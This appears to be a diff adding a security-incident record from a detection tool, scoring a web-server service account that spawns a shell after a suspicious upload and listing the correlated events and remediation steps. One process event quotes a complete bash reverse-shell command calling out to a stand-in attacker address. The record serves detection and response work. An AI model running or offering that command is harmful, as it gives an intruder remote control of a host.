@@ -1,0 +1,23 @@
+INCIDENT_ID=INC-1789924220-001
+PATTERN=REVERSE_SHELL_ROGUE_BEACON
+RULE_ID=RULE_004
+RULE_NAME=REVERSE_SHELL_ROGUE_BEACON
+MITRE_ID=T1059.004
+PRIMARY_ACTOR=www-data
+TARGET_USER=www-data
+TIME_SPAN_SECONDS=10
+EVENT_SOURCES=network syslog process
+BASE_WEIGHT=90
+VELOCITY_MULTIPLIER=1.25
+ROOT_MULTIPLIER=1.00
+MULTI_SOURCE_MULTIPLIER=1.20
+FREQUENCY_BONUS=0
+FINAL_SCORE=100
+FINAL_SEVERITY=CRITICAL
+DESCRIPTION=Non-interactive/service account spawning interactive shell with active outbound socket
+REMEDIATION=Immediately terminate process tree (kill -9), isolate host from network, analyze payload binary, inspect web server access logs
+---EVENTS---
+1789924215|2026-09-20 17:10:15|syslog|WEB_ACCESS|WARNING|www-data|203.0.113.88|2400|nginx[2400]: 203.0.113.88 - - [20/Sep/2026:17:10:15 +0000] "POST /api/upload.php HTTP/1.1" 200 452 "-" "python-requests/2.28"
+1789924218|2026-09-20 17:10:18|syslog|FIREWALL_BLOCK|INFO|system|203.0.113.88|0|Firewall dropped inbound packet from 203.0.113.88 targeting port 8080 (TCP)
+1789924220|2026-09-20 17:10:20|process|REVERSE_SHELL|CRITICAL|www-data|local|15400|Suspicious interactive shell spawned by service account: www-data /bin/bash -i >& /dev/tcp/203.0.113.88/4444 0>&1 (PID 15400)
+1789924225|2026-09-20 17:10:25|network|SUSPICIOUS_OUTBOUND|CRITICAL|www-data|203.0.113.88|15400|Outbound connection established to suspicious port: 192.168.1.50:49210 -> 203.0.113.88:4444 (Proc: bash)
